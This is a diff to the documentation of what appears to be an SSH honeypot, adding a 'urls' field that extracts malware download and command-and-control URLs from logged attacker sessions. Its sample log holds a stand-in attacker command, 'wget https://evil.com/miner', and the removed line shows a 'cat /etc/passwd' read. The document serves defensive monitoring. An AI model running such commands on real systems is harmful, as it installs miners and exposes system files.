@@ -271,14 +271,17 @@ In addition to per-command logs, completed SSH sessions are written as full JSON
   },
   "commands": [
     {"timestamp": "2026-03-01T00:00:01Z", "command": "ls", "output": "file1\nfile2\nfile3", "duration_ms": 0},
-    {"timestamp": "2026-03-01T00:00:02Z", "command": "cat /etc/passwd", "output": "root:x:0:0:root:/root:/bin/bash\n...", "duration_ms": 1}
-  ]
+    {"timestamp": "2026-03-01T00:00:02Z", "command": "wget https://evil.com/miner -O /tmp/miner", "output": "", "duration_ms": 1}
+  ],
+  "urls": ["https://evil.com/miner"]
 }
 ```
 
 Each document includes reverse DNS lookup results, the password used for authentication, and a capped list of commands (max 10,000 per session). Each command entry includes:
 - `output`: The command's response text (omitted if empty, truncated to 16KB)
 - `duration_ms`: Execution time in milliseconds
+
+The document also includes a `urls` field containing all unique URLs extracted from the attacker's commands (HTTP, HTTPS, FTP). This makes it easy to identify malware download locations, C2 servers, and other indicators of compromise without parsing individual commands. URLs are deduplicated, capped at 1,000 per session, and individually limited to 2,048 characters.
 
 ## Supported SSH Commands
 
